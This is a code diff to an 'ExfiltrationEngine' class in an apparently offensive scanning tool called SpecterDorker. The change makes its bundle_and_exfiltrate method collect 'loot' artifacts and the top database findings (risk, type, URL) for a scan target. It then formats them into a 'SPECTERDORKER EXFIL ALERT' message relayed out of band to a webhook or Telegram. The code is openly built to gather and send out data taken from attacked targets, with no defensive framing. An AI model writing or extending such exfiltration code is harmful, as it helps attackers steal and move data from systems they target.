@@ -36,12 +36,12 @@ class ExfiltrationEngine:
             return False
 
     @classmethod
-    def bundle_and_exfiltrate(cls, scan_id: int, target: str, loot_directory: str = "loot", webhook_url: str = None, tg_token: str = None, tg_chat: str = None):
-        """Scans the local loot directory for scan artifacts and triggers out-of-band relays."""
+    def bundle_and_exfiltrate(cls, scan_id: int, target: str, db=None, loot_directory: str = "loot", webhook_url: str = None, tg_token: str = None, tg_chat: str = None):
+        """Scans the local loot directory and database for scan artifacts and triggers out-of-band relays."""
         cls.status_summary = {"exfiltrated_files": 0, "status": "FAILED"}
         
         if not os.path.exists(loot_directory):
-            return cls.status_summary
+            os.makedirs(loot_directory, exist_ok=True)
 
         exported_files = []
         for filename in os.listdir(loot_directory):
@@ -49,8 +49,26 @@ class ExfiltrationEngine:
                 filepath = os.path.join(loot_directory, filename)
                 exported_files.append(filepath)
 
-        # Build notification summary
-        summary_msg = f"🚨 *SPECTERDORKER EXFIL ALERT* 🚨\n- **Scan ID:** `{scan_id}`\n- **Target:** `{target}`\n- **Artifacts Carved:** `{len(exported_files)}`"
+        # --- EXTRACT LIVE FINDINGS FROM DB FOR TELEGRAM PAYLOAD ---
+        findings_snippet = []
+        if db:
+            try:
+                raw_findings = db.get_scan_findings(scan_id)
+                for f in raw_findings[:8]:  # Limit to top 8 items to stay within Telegram message length limits
+                    findings_snippet.append(f"• *{f.get('risk')}* | `{f.get('type')}`\n  `{f.get('url')}`")
+            except Exception:
+                pass
+
+        findings_text = "\n".join(findings_snippet) if findings_snippet else "_No critical findings recorded or DB unlinked._"
+
+        # Build detailed intelligence report message
+        summary_msg = (
+            f"🚨 *SPECTERDORKER EXFIL ALERT* 🚨\n\n"
+            f"- **Scan ID:** `{scan_id}`\n"
+            f"- **Target:** `{target}`\n"
+            f"- **Artifacts Carved:** `{len(exported_files)}`\n\n"
+            f"*Top Carved Intelligence:*\n{findings_text}"
+        )
 
         if webhook_url:
             cls.dispatch_webhook(webhook_url, {
